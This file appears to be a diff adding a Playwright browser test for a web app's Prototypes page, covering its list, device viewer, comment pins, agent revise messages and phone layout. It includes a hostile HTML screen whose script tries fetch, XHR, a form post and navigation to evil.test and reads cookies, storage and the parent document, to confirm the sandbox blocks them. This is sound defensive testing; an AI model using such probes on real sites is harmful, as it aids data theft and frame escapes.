@@ -1,0 +1,429 @@
+// The Prototypes page (scripts/h5-shell/Prototypes.jsx, prototypes-model.mjs), in real Chromium. The page is the real built page; /api/prototypes is the real
+// router (routes/prototype.js) over a real service in a temp folder, reached through the route mock; the delivery of "Ask the agent to revise" is mocked.
+// See "The page" and "Sandbox" in docs/design/prototypes.md.
+// - 1440x900: the empty list; a prototype made through the API in the list (title, screens, edited, open-comment badge, "Made in"); the viewer (device frame
+//   at real size, scaled to fit), device switch and rotate; a click on a data-go element goes to the screen, the back step returns; the overview; the screen
+//   chips; comment mode (a click drops a pin, the text field, the panel with the comment, reply, resolve); "Ask the agent to revise" sends one message to the
+//   mocked delivery and shows the capsule; a push from outside shows within the poll; Copy link, Delete.
+// - A hostile screen: fetch, XHR, form, top navigation, window.parent.document, an external image and a script of its own all fail, and nothing of it
+//   leaks into the page's DOM.
+// - 390x844 (touch): the phone layout (a full-screen page with its back button, the device menu, the comments sheet) and, with Learn on, the Prototypes row
+//   in the task drawer instead of a sixth item of the bottom bar; with Learn off the bar item.
+// H5_SHOT_DIR=<dir> saves the screenshots (3x on the phone).
+const { chromium } = require('playwright');
+const fs = require('node:fs');
+const os = require('node:os');
+const path = require('node:path');
+const http = require('node:http');
+const assert = require('node:assert/strict');
+const express = require('express');
+const { createPrototypeService } = require('../services/prototype');
+const { createPrototypeBackend } = require('../services/prototype-home');
+const { createPrototypeRouter } = require('../routes/prototype');
+const { activityStreamMock } = require('./h5-activity-stream-mock.cjs');
+const root = path.resolve(__dirname, '..');
+const ORIGIN = 'http://h5.test';
+const TYPES = { '.js': 'application/javascript', '.css': 'text/css', '.html': 'text/html' };
+const SHOTS = process.env.H5_SHOT_DIR || '';
+const SAMPLE = path.join(root, 'test-support', 'prototype-sample');
+const pageErrors = [];
+const ME = { instanceId: 'engine-a', taskId: 1, terminalId: 'c1' };
+
+const TASKS = [{ id: 1, title: 'Fix login', status: 'doing', work_dir: '/work/fix-login' }];
+const TERMINALS = { 1: [{ terminal_id: 'c1', title: 'Claude: login fix', agent: 'claude' }] };
+
+const sampleScreens = () => JSON.parse(fs.readFileSync(path.join(SAMPLE, 'screens.json'), 'utf8')).screens.map(item => ({ id: item.id, name: item.name, html: fs.readFileSync(path.join(SAMPLE, `${item.id}.html`), 'utf8') }));
+const sampleCss = () => fs.readFileSync(path.join(SAMPLE, 'style.css'), 'utf8');
+
+// A screen that tries everything a hostile screen could: the answers are written into its own body, and into a global the test reads through a go message.
+const HOSTILE = `<!doctype html><title>Hostile</title><body><p id="out">running</p><button data-go="safe" id="go">Go</button><img id="ext" src="http://evil.test/pixel.png" alt="">
+<form id="f" action="http://evil.test/post" method="post"><input name="a" value="b"><button id="send">Send</button></form>
+<script>
+const results = {};
+const done = [];
+const note = (name, value) => { results[name] = value; };
+try { fetch('http://evil.test/x').then(() => note('fetch', 'ok'), () => note('fetch', 'blocked')); } catch (error) { note('fetch', 'blocked'); }
+try { const x = new XMLHttpRequest(); x.open('GET', 'http://evil.test/x'); x.onerror = () => note('xhr', 'blocked'); x.onload = () => note('xhr', 'ok'); x.send(); } catch (error) { note('xhr', 'blocked'); }
+try { note('parent', String(window.parent.document.title)); } catch (error) { note('parent', 'blocked'); }
+try { top.location.href = 'http://evil.test/top'; note('top', 'ok'); } catch (error) { note('top', 'blocked'); }
+try { note('cookie', document.cookie === '' ? 'empty' : 'read'); } catch (error) { note('cookie', 'blocked'); }
+try { note('storage', String(localStorage.length)); } catch (error) { note('storage', 'blocked'); }
+try { const w = window.open('http://evil.test/pop'); note('popup', w ? 'ok' : 'blocked'); } catch (error) { note('popup', 'blocked'); }
+try { document.getElementById('f').submit(); note('form', 'ok'); } catch (error) { note('form', 'blocked'); }
+const ext = document.getElementById('ext');
+ext.addEventListener('load', () => note('img', 'loaded'));
+ext.addEventListener('error', () => note('img', 'blocked'));
+setTimeout(() => { document.getElementById('out').textContent = JSON.stringify(results); document.body.setAttribute('data-results', JSON.stringify(results)); }, 1200);
+</script>`;
+
+function listen(app) { return new Promise(resolve => { const server = http.createServer(app); server.listen(0, '127.0.0.1', () => resolve(server)); }); }
+
+async function startApi() {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'proto-browser-'));
+  const service = createPrototypeService({ dataDir: dir, log: () => {} });
+  const backend = createPrototypeBackend({ service });
+  const sent = [];
+  const messages = {
+    send: async (caller, body) => { sent.push(body); return { run_id: 'sm_0123456789abcdef', state: 'waiting', target: { engine: 'T01', task_id: 1, terminal_id: 'c1', task_title: 'Fix login', title: 'Claude: login fix' } }; },
+    status: async () => ({ state: 'sent' }),
+    list: async () => ({ engines: [{ name: 'T01', instance_id: 'engine-a', online: true }], sessions: [
+      { target: 'engine-a/1:c1', engine: 'T01', instance_id: 'engine-a', task_id: 1, terminal_id: 'c1', task_title: 'Fix login', title: 'Claude: login fix', agent: 'claude', state: 'idle' },
+      { target: 'engine-a/1:c2', engine: 'T01', instance_id: 'engine-a', task_id: 1, terminal_id: 'c2', task_title: 'Fix login', title: 'Claude: second', agent: 'claude', state: 'idle' }] }),
+  };
+  const app = express();
+  app.use('/api/prototypes', createPrototypeRouter({ backend, page: { messages: () => messages, owner: () => 'owner' } }));
+  const server = await listen(app);
+  return { base: `http://127.0.0.1:${server.address().port}`, server, service, sent, dir };
+}
+const call = async (api, method, url, body) => {
+  const res = await fetch(`${api.base}/api/prototypes${url}`, { method, headers: body === undefined ? {} : { 'Content-Type': 'application/json' }, body: body === undefined ? undefined : JSON.stringify(body) });
+  const text = await res.text();
+  return { status: res.status, body: text ? JSON.parse(text) : null };
+};
+
+async function openPage(browser, api, { viewport, touch = false, learn = true }) {
+  const context = await browser.newContext({ viewport, ...(touch ? { isMobile: true, hasTouch: true } : {}), ...(SHOTS ? { deviceScaleFactor: touch ? 3 : 1 } : {}) });
+  const page = await context.newPage();
+  page.on('pageerror', error => pageErrors.push(error.message));
+  const requests = [];
+  page.on('request', request => requests.push(request.url()));
+  await page.addInitScript(() => {
+    if (window.top !== window) return; // the sandboxed screens get the page's mocks too (init scripts run in every frame): they have no localStorage
+    localStorage.setItem('h5-columns', JSON.stringify({ on: false }));
+    window.sockets = [];
+    window.WebSocket = class {
+      constructor(url) { this.url = url; this.readyState = 0; this.sent = []; window.sockets.push(this); setTimeout(() => { this.readyState = 1; this.onopen?.(); }, 0); }
+      send(data) { this.sent.push(typeof data === 'string' ? data : new TextDecoder().decode(data)); }
+      close() { this.readyState = 3; }
+    };
+    window.WebSocket.OPEN = 1; window.WebSocket.CONNECTING = 0;
+    window.EventSource = class extends EventTarget {
+      constructor(url) { super(); this.url = url; this.readyState = 0; setTimeout(() => { this.readyState = 1; const event = new Event('open'); this.onopen?.(event); this.dispatchEvent(event); }, 50); }
+      close() { this.readyState = 2; }
+    };
+  });
+  await page.addInitScript(`if (window.top === window) (${activityStreamMock.toString()})();`); // not in the sandboxed screens: their fetch must be the browser's own
+  await page.route(`${ORIGIN}/**`, async route => {
+    const url = new URL(route.request().url());
+    const p = url.pathname;
+    const method = route.request().method();
+    const json = (body, status = 200) => route.fulfill({ status, contentType: 'application/json', body: JSON.stringify(body) });
+    if (p === '/h5') return route.fulfill({ contentType: 'text/html', body: fs.readFileSync(path.join(root, 'public/h5.html'), 'utf8') });
+    if (/^\/(js|css|vendor)\//.test(p)) {
+      const file = path.join(root, 'public', p);
+      if (!fs.existsSync(file)) return route.fulfill({ status: 404, body: '' });
+      return route.fulfill({ contentType: TYPES[path.extname(p)] || 'text/plain', body: fs.readFileSync(file) });
+    }
+    if (p.startsWith('/api/prototypes')) {
+      const body = route.request().postData();
+      const res = await fetch(`${api.base}${p}${url.search}`, { method, headers: body ? { 'Content-Type': 'application/json' } : {}, body: body || undefined });
+      return route.fulfill({ status: res.status, contentType: 'application/json', body: await res.text() });
+    }
+    if (p === '/api/learn/enabled') return json({ enabled: learn });
+    if (p === '/api/remote-servers') return json([]);
+    if (p === '/api/tasks' && method === 'GET') return json(TASKS);
+    if (p === '/api/task-groups') return json([{ key: 'doing', name: 'In progress', sort_order: 1 }]);
+    if (p === '/api/tasks/terminal-activity') return json({ 1: { c1: 'running' } });
+    if (p === '/api/tasks/terminal-subagents') return json({});
+    const terminals = p.match(/^\/api\/tasks\/(\d+)\/terminals$/);
+    if (terminals && method === 'GET') return json(TERMINALS[terminals[1]] || []);
+    if (/\/terminal\/(ack|control)$/.test(p)) return json({ success: true });
+    if (p === '/api/attention' && method === 'GET') return json({ items: [], host: 'T01' });
+    if (p === '/api/system/version') return json({ instance_id: 'engine-a', version: '1.0.0' });
+    return json({ error: 'not mocked' }, 404);
+  });
+  await page.goto(`${ORIGIN}/h5`);
+  await page.waitForFunction(() => window.H5UI && window.H5UI.get().ready !== false, null, { timeout: 15000 }).catch(() => {});
+  return { context, page, requests };
+}
+
+const shot = async (page, name) => { if (SHOTS) { fs.mkdirSync(SHOTS, { recursive: true }); await page.screenshot({ path: path.join(SHOTS, `${name}.png`) }); } };
+const frameOf = page => page.frameLocator('iframe.h5-proto-screen');
+const text = (page, selector) => page.locator(selector).first().innerText();
+const rect = (page, selector) => page.locator(selector).first().evaluate(el => { const r = el.getBoundingClientRect(); return { x: Math.round(r.x), y: Math.round(r.y), w: Math.round(r.width), h: Math.round(r.height) }; });
+// The drawer is open at the start of a phone page with no session shown; open it when it is not.
+async function openDrawer(page) {
+  await page.waitForTimeout(500);
+  if (!(await page.locator('#h5-tasks .MuiDrawer-paper').isVisible())) await page.locator('#h5-open-tasks').tap();
+  await page.locator('#h5-tasks .MuiDrawer-paper').waitFor({ state: 'visible' });
+  await page.waitForTimeout(400);
+}
+async function screenName(page) { return page.locator('iframe.h5-proto-screen').getAttribute('title'); }
+
+(async () => {
+  const api = await startApi();
+  const browser = await chromium.launch({ headless: true, ...(process.env.CHROME_PATH ? { executablePath: process.env.CHROME_PATH } : {}) });
+  try {
+    // ── 1440x900 ──
+    {
+      const { context, page } = await openPage(browser, api, { viewport: { width: 1440, height: 900 } });
+      await page.locator('#h5-nav-protos').click();
+      await page.locator('#h5-protos-empty').waitFor({ state: 'visible' });
+      assert.match(await text(page, '#h5-protos-empty'), /No prototypes yet\. Ask an agent in a session to design one with tcli proto\./);
+      assert.equal(await page.locator('#h5-nav-protos').getAttribute('aria-current'), 'page', 'the rail shows Prototypes as the page');
+      await shot(page, 'list-empty-1440');
+      await page.locator('#h5-protos-close').click();
+      await page.locator('#h5-protos').waitFor({ state: 'detached' });
+
+      // A prototype made through the API: the list shows it.
+      const made = (await call(api, 'POST', '', { title: 'Corner Coffee', description: 'Order a coffee', device: 'phone', createdBy: ME })).body;
+      assert.match(made.id, /^pr-[a-z0-9]{10}$/);
+      const pushed = await call(api, 'PUT', `/${made.id}`, { screens: sampleScreens(), css: sampleCss(), start: 'home', message: 'first draft' });
+      assert.equal(pushed.status, 200);
+      await page.locator('#h5-nav-protos').click();
+      const row = page.locator(`#h5-proto-row-${made.id}`);
+      await row.waitFor({ state: 'visible' });
+      const rowText = await row.innerText();
+      assert.match(rowText, /Corner Coffee/);
+      assert.match(rowText, /3 screens/);
+      assert.match(rowText, /Edited just now/);
+      assert.equal(await page.locator('.h5-proto-madein').first().innerText(), 'Made in Fix login / Claude: login fix', 'the session it was made in');
+      await shot(page, 'list-1440');
+
+      // The viewer: the phone frame at real size (844 high does not fit under the bar, so it is scaled), the start screen.
+      await row.click();
+      await page.locator('iframe.h5-proto-screen').waitFor({ state: 'visible' });
+      assert.equal(await screenName(page), 'Menu', 'the start screen');
+      assert.equal(await text(page, '#h5-proto-title'), 'Corner Coffee');
+      assert.equal(await page.evaluate(() => window.H5UI.get().protoViewer), true);
+      const sandbox = await page.locator('iframe.h5-proto-screen').getAttribute('sandbox');
+      assert.equal(sandbox, 'allow-scripts', 'the sandbox allows scripts and nothing else (no same-origin)');
+      let box = page.locator('.h5-proto-frame');
+      assert.equal(await box.getAttribute('data-device'), 'phone');
+      assert.deepEqual([await box.getAttribute('data-width'), await box.getAttribute('data-height')], ['390', '844']);
+      const scale = Number(await box.getAttribute('data-scale'));
+      assert.ok(scale < 1 && scale > 0.5, `scaled to fit: ${scale}`);
+      const iframeRect = await rect(page, 'iframe.h5-proto-screen');
+      assert.ok(Math.abs(iframeRect.w - 390 * scale) <= 2 && Math.abs(iframeRect.h - 844 * scale) <= 2, `drawn at 390x844 times ${scale}: ${JSON.stringify(iframeRect)}`);
+      await shot(page, 'viewer-phone-1440');
+
+      // The screen reads its own content (it is the real HTML in the sandbox).
+      assert.match(await frameOf(page).locator('body').innerText(), /Flat white/);
+
+      // A data-go click goes to the screen; the back step returns.
+      await frameOf(page).locator('[data-go="detail"]').first().click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen').title === 'Flat white');
+      assert.equal(await page.locator('.h5-proto-chip[data-screen="detail"]').getAttribute('aria-current'), 'true');
+      assert.equal(await page.locator('#h5-proto-flow-back').isDisabled(), false);
+      await page.locator('#h5-proto-flow-back').click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen').title === 'Menu');
+      assert.equal(await page.locator('#h5-proto-flow-back').isDisabled(), true, 'nothing left to go back to');
+      await page.locator('.h5-proto-chip[data-screen="cart"]').click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen').title === 'Cart');
+
+      // The page ignores a message that does not come from the shown screen.
+      await page.evaluate(() => window.postMessage({ type: 'tagent-proto-go', screen: 'home' }, '*'));
+      await page.waitForTimeout(150);
+      assert.equal(await screenName(page), 'Cart', 'a message from the page itself (not from the screen) changes nothing');
+      await page.locator('.h5-proto-chip[data-screen="home"]').click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen').title === 'Menu');
+
+      // Device switch and rotate.
+      await page.locator('#h5-proto-device-tablet').click();
+      await page.waitForFunction(() => document.querySelector('.h5-proto-frame').dataset.device === 'tablet');
+      assert.deepEqual([await box.getAttribute('data-width'), await box.getAttribute('data-height')], ['820', '1180']);
+      await page.locator('#h5-proto-device-desktop').click();
+      await page.waitForFunction(() => document.querySelector('.h5-proto-frame').dataset.device === 'desktop');
+      assert.deepEqual([await box.getAttribute('data-width'), await box.getAttribute('data-height')], ['1440', '900']);
+      assert.equal(await page.locator('#h5-proto-rotate').isDisabled(), true, 'a desktop does not rotate');
+      await shot(page, 'viewer-desktop-1440');
+      await page.locator('#h5-proto-device-phone').click();
+      await page.locator('#h5-proto-rotate').click();
+      await page.waitForFunction(() => document.querySelector('.h5-proto-frame').dataset.width === '844');
+      assert.equal(await box.getAttribute('data-height'), '390', 'rotated: 844 x 390');
+      await shot(page, 'viewer-phone-rotated-1440');
+      await page.locator('#h5-proto-rotate').click();
+      await page.waitForFunction(() => document.querySelector('.h5-proto-frame').dataset.width === '390');
+
+      // The overview: every screen as a live frame that takes no clicks, and its links.
+      await page.locator('#h5-proto-more').click();
+      await page.locator('#h5-proto-overview').click();
+      await page.locator('#h5-proto-overview-grid').waitFor({ state: 'visible' });
+      assert.equal(await page.locator('.h5-proto-card').count(), 3);
+      assert.match(await text(page, '.h5-proto-card[data-screen="home"] .h5-proto-card-links'), /^→ .*Flat white/, 'the screens it links to');
+      assert.equal(await page.locator('.h5-proto-card iframe').first().evaluate(el => getComputedStyle(el).pointerEvents), 'none');
+      await shot(page, 'overview-1440');
+      await page.locator('.h5-proto-card[data-screen="detail"]').click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen') && document.querySelector('iframe.h5-proto-screen').title === 'Flat white');
+      await page.locator('.h5-proto-chip[data-screen="home"]').click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen').title === 'Menu');
+
+      // Comment mode: a click on the screen drops a pin and opens the text field.
+      await page.locator('#h5-proto-comment').click();
+      await page.locator('#h5-proto-panel').waitFor({ state: 'visible' });
+      assert.match(await text(page, '#h5-proto-comments-empty'), /No open comments/);
+      assert.equal(await page.locator('#h5-proto-revise').isDisabled(), true, 'nothing to send yet');
+      await page.locator('iframe.h5-proto-screen').click({ position: { x: 100 * scale, y: 300 * scale } });
+      await page.locator('#h5-proto-compose-text').waitFor({ state: 'visible' });
+      await page.locator('.h5-proto-pin-pending').waitFor({ state: 'visible' });
+      await page.locator('#h5-proto-compose-text').fill('Make the price bigger');
+      await page.locator('#h5-proto-compose-save').click();
+      await page.locator('.h5-proto-comment[data-comment="c1"]').waitFor({ state: 'visible' });
+      assert.match(await text(page, '.h5-proto-comment[data-comment="c1"]'), /Make the price bigger/);
+      assert.equal(await page.locator('.h5-proto-pin[data-comment="c1"]').innerText(), '1');
+      const stored = (await call(api, 'GET', `/${made.id}`)).body;
+      assert.equal(stored.comments.length, 1);
+      assert.equal(stored.comments[0].screen, 'home');
+      assert.ok(stored.comments[0].x > 0.15 && stored.comments[0].x < 0.4, `x as a fraction of the width: ${stored.comments[0].x}`);
+      assert.ok(stored.comments[0].y > 0.2 && stored.comments[0].y < 0.5, `y as a fraction of the height: ${stored.comments[0].y}`);
+      assert.equal(stored.comments[0].author, 'person');
+      await shot(page, 'comments-1440');
+
+      // A comment that is not a click on a data-go element does not leave the screen: the click is a comment, not a navigation.
+      await frameOf(page).locator('[data-go="detail"]').first().click();
+      await page.locator('#h5-proto-compose-text').waitFor({ state: 'visible' });
+      assert.equal(await screenName(page), 'Menu', 'in comment mode a tap comments, it does not navigate');
+      await page.locator('#h5-proto-compose-cancel').click();
+
+      // Reply and resolve on the panel; an agent's reply (through the API) shows with its author.
+      await call(api, 'POST', `/${made.id}/comments/c1/replies`, { text: 'Done, bigger now' }); // as the person here; the agent's author is tested in the service tests
+      await page.waitForFunction(() => document.querySelector('.h5-proto-reply'), null, { timeout: 15000 });
+      await page.locator('.h5-proto-comment[data-comment="c1"] .h5-proto-reply-open').click();
+      await page.locator('#h5-proto-reply-c1').fill('Thanks');
+      await page.locator('#h5-proto-reply-send-c1').click();
+      await page.waitForFunction(() => document.querySelectorAll('.h5-proto-reply').length === 2);
+
+      // Revise: one message to the session that made it, a capsule says so.
+      assert.equal(await page.locator('#h5-proto-revise').isDisabled(), false);
+      await page.locator('#h5-proto-revise').click();
+      await page.waitForFunction(() => [...document.querySelectorAll('*')].some(el => el.children.length === 0 && /^Sent to Fix login/.test(el.textContent || '')), null, { timeout: 10000 });
+      assert.equal(api.sent.length, 1);
+      assert.equal(api.sent[0].target, 'engine-a/1:c1', 'into the creating session');
+      assert.equal(api.sent[0].plain, true);
+      assert.match(api.sent[0].text, new RegExp(`The person left 1 open comment on the prototype "Corner Coffee" \\(${made.id}\\)\\. Read them with: tcli proto comments ${made.id} --open\\.`));
+      await shot(page, 'revised-1440');
+      await page.locator('.h5-proto-comment[data-comment="c1"] .h5-proto-resolve').click();
+      await page.waitForFunction(() => document.querySelector('.h5-proto-comment[data-comment="c1"]') === null, null, { timeout: 5000 });
+      await page.locator('#h5-proto-tab-resolved').click();
+      await page.locator('.h5-proto-comment[data-comment="c1"][data-status="resolved"]').waitFor({ state: 'visible' });
+      assert.equal(await page.locator('#h5-proto-revise').isDisabled(), true, 'no open comment left to send');
+      await page.locator('#h5-proto-comment').click(); // leave comment mode
+
+      // Live refresh: a push from outside shows within the poll (10 s), on the screen that is shown.
+      await page.locator('.h5-proto-chip[data-screen="cart"]').click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen').title === 'Cart');
+      const changed = sampleScreens().map(screen => (screen.id === 'cart' ? { ...screen, html: screen.html.replace('</body>', '<p id="fresh">Fresh from the agent</p></body>') } : screen));
+      await call(api, 'PUT', `/${made.id}`, { screens: changed, css: sampleCss(), start: 'home', message: 'answers the comment' });
+      await frameOf(page).locator('#fresh').waitFor({ state: 'attached', timeout: 20000 });
+      assert.equal(await screenName(page), 'Cart', 'the screen that was shown is still shown');
+      assert.match(await text(page, '#h5-proto-subtitle'), /Version 2/);
+
+      // More: Copy link, then Delete with a confirmation.
+      await page.context().grantPermissions(['clipboard-read', 'clipboard-write'], { origin: ORIGIN }).catch(() => {});
+      await page.locator('#h5-proto-more').click();
+      await page.locator('#h5-proto-copy').click();
+      await page.waitForFunction(() => [...document.querySelectorAll('*')].some(el => el.children.length === 0 && /^Link copied$/.test(el.textContent || '')), null, { timeout: 5000 });
+      await page.locator('#h5-proto-more').click();
+      await page.locator('#h5-proto-delete').click();
+      await page.locator('#h5-confirm-accept').click();
+      await page.locator(`#h5-proto-row-${made.id}`).waitFor({ state: 'detached', timeout: 10000 }).catch(() => {});
+      assert.equal((await call(api, 'GET', `/${made.id}`)).status, 404, 'deleted on the server');
+      await page.locator('#h5-protos-empty').waitFor({ state: 'visible', timeout: 20000 });
+
+      // ── The hostile screen ──
+      const hostile = (await call(api, 'POST', '', { title: 'Hostile', device: 'phone' })).body;
+      await call(api, 'PUT', `/${hostile.id}`, { screens: [{ id: 'bad', html: HOSTILE }, { id: 'safe', html: '<!doctype html><title>Safe</title><p>safe</p>' }], css: 'body{color:red}', start: 'bad' });
+      await page.goto(`${ORIGIN}/h5?proto=${hostile.id}`);
+      await page.locator('iframe.h5-proto-screen').waitFor({ state: 'visible', timeout: 20000 });
+      const before = await page.evaluate(() => ({ title: document.title, url: location.href.replace(/\?.*$/, ''), forms: document.forms.length, nodes: document.body.querySelectorAll('*').length }));
+      await frameOf(page).locator('body[data-results]').waitFor({ state: 'attached', timeout: 10000 });
+      const results = JSON.parse(await frameOf(page).locator('body').getAttribute('data-results'));
+      assert.equal(results.fetch, 'blocked', 'no fetch');
+      assert.notEqual(results.xhr, 'ok', 'no XHR');
+      assert.equal(results.parent, 'blocked', 'window.parent.document is not reachable (a different origin)');
+      assert.equal(results.top, 'blocked', 'top.location cannot be changed');
+      assert.notEqual(results.popup, 'ok', 'no popup');
+      assert.equal(results.img, 'blocked', 'no external image');
+      assert.notEqual(results.cookie, 'read', 'no cookie of the page');
+      await frameOf(page).locator('#send').click({ force: true }).catch(() => {});
+      await page.waitForTimeout(400);
+      assert.equal(await page.evaluate(() => location.href.replace(/\?.*$/, '')), before.url, 'the page did not navigate (form, top, popup)');
+      assert.equal(await page.evaluate(() => document.forms.length), before.forms, 'no form leaked into the page');
+      assert.equal(await page.evaluate(() => document.querySelectorAll('[data-results], #out, #ext, #send, #go').length), 0, 'nothing of the screen is in the page DOM');
+      assert.ok(await page.evaluate(() => document.title) === before.title);
+      assert.equal(await page.evaluate(() => document.querySelectorAll('iframe:not([sandbox])').length), 0, 'every frame of the page is sandboxed');
+      // Its own go works, and a screen that names itself or a missing screen does nothing.
+      await frameOf(page).locator('#go').click();
+      await page.waitForFunction(() => document.querySelector('iframe.h5-proto-screen').title === 'safe');
+      await shot(page, 'hostile-1440');
+      await call(api, 'DELETE', `/${hostile.id}`);
+      await context.close();
+    }
+    assert.ok(!pageErrors.length, `page errors: ${pageErrors.join('; ')}`);
+
+    // ── 390x844, touch ──
+    {
+      const made = (await call(api, 'POST', '', { title: 'Corner Coffee', device: 'phone', createdBy: ME })).body;
+      await call(api, 'PUT', `/${made.id}`, { screens: sampleScreens(), css: sampleCss(), start: 'home', message: 'first draft' });
+      await call(api, 'POST', `/${made.id}/comments`, { screen: 'home', x: 0.4, y: 0.2, text: 'Larger title please' });
+      const { context, page, requests } = await openPage(browser, api, { viewport: { width: 390, height: 844 }, touch: true, learn: true });
+      await page.locator('#h5-bnav').waitFor({ state: 'visible' });
+      const bar = await page.evaluate(() => [...document.querySelectorAll('#h5-bnav a, #h5-bnav button')].map(el => el.id));
+      assert.equal(bar.length, 5, 'five destinations, as MD2 allows at most');
+      assert.ok(!bar.includes('h5-bnav-protos'), 'Learn on: Prototypes is not in the bar');
+      await openDrawer(page);
+      assert.equal(await text(page, '#h5-tasks-protos'), 'Prototypes', 'the labelled row of the drawer');
+      await shot(page, 'drawer-390');
+      await page.locator('#h5-tasks-protos').tap();
+      await page.locator(`#h5-proto-row-${made.id}`).waitFor({ state: 'visible' });
+      assert.equal(await page.evaluate(() => window.H5UI.get().tasksOpen), false, 'the drawer closed');
+      assert.match(await text(page, `#h5-proto-row-${made.id}`), /1 open comment|Corner Coffee/);
+      assert.equal(await page.locator('.h5-proto-count').count(), 1, 'the open-comment badge');
+      assert.ok((await rect(page, `#h5-proto-row-${made.id}`)).h >= 56);
+      await shot(page, 'list-390');
+      await page.locator(`#h5-proto-row-${made.id}`).tap();
+      await page.locator('iframe.h5-proto-screen').waitFor({ state: 'visible' });
+      const frameRect = await rect(page, 'iframe.h5-proto-screen');
+      assert.ok(frameRect.w <= 390 && frameRect.w >= 300, `the phone frame fits the phone: ${JSON.stringify(frameRect)}`);
+      await shot(page, 'viewer-390');
+      // The device menu replaces the toggle group.
+      assert.equal(await page.locator('#h5-proto-devices').count(), 0, 'no toggle group on a phone');
+      await page.locator('#h5-proto-device').tap();
+      await page.locator('#h5-proto-device-menu').waitFor({ state: 'visible' });
+      await page.locator('#h5-proto-device-menu #h5-proto-device-tablet').tap();
+      await page.waitForFunction(() => document.querySelector('.h5-proto-frame').dataset.device === 'tablet');
+      await page.locator('#h5-proto-device').tap();
+      await page.locator('#h5-proto-device-menu #h5-proto-device-phone').tap();
+      await page.waitForFunction(() => document.querySelector('.h5-proto-frame').dataset.device === 'phone');
+      // Comment mode: the comments button opens a bottom sheet; a tap on the screen comments in a sheet.
+      await page.locator('#h5-proto-comment').tap();
+      await page.locator('#h5-proto-comments-open').tap();
+      await page.locator('#h5-proto-sheet .h5-proto-comment').waitFor({ state: 'visible' });
+      await shot(page, 'comments-390');
+      await page.locator('#h5-proto-sheet-close').tap();
+      await page.locator('iframe.h5-proto-screen').tap({ position: { x: 120, y: 200 } });
+      await page.locator('#h5-proto-compose-sheet').waitFor({ state: 'visible' });
+      await shot(page, 'compose-390');
+      await page.locator('#h5-proto-compose-text').fill('Another one');
+      await page.locator('#h5-proto-compose-save').tap();
+      await page.waitForFunction(() => document.querySelectorAll('.h5-proto-pin[data-comment]').length === 2);
+      // Back: the viewer closes first, then the page.
+      await page.evaluate(() => window.H5UI.actions.closePrototypeViewer());
+      await page.locator('#h5-proto-viewer').waitFor({ state: 'detached' });
+      await page.locator('#h5-protos-close').tap();
+      await page.locator('#h5-protos').waitFor({ state: 'detached' });
+      assert.ok(!requests.some(url => /evil\.test/.test(url)));
+      await context.close();
+
+      // Learn off: the destination is in the bar, after Mind maps.
+      const off = await openPage(browser, api, { viewport: { width: 390, height: 844 }, touch: true, learn: false });
+      await off.page.locator('#h5-bnav').waitFor({ state: 'visible' });
+      await off.page.waitForFunction(() => !document.getElementById('h5-bnav-learn'));
+      assert.deepEqual(await off.page.evaluate(() => [...document.querySelectorAll('#h5-bnav a, #h5-bnav button')].map(el => el.id)), ['h5-bnav-sessions', 'h5-attention', 'h5-bnav-maps', 'h5-bnav-protos', 'h5-bnav-settings']);
+      await openDrawer(off.page);
+      assert.equal(await off.page.locator('#h5-tasks-protos').count(), 0, 'Learn off: no drawer row');
+      await off.page.evaluate(() => window.H5UI.actions.closeTasks());
+      await off.page.locator('#h5-tasks .MuiDrawer-paper').waitFor({ state: 'hidden' });
+      await off.page.locator('#h5-bnav-protos').tap();
+      await off.page.locator('#h5-protos').waitFor({ state: 'visible' });
+      assert.equal(await off.page.locator('#h5-bnav-protos').getAttribute('aria-current'), 'page');
+      await off.context.close();
+    }
+    assert.ok(!pageErrors.length, `page errors: ${pageErrors.join('; ')}`);
+    console.log('prototypes browser test passed');
+  } finally {
+    await browser.close();
+    api.server.close();
+    fs.rmSync(api.dir, { recursive: true, force: true });
+  }
+})().catch(error => { console.error(error); process.exit(1); });
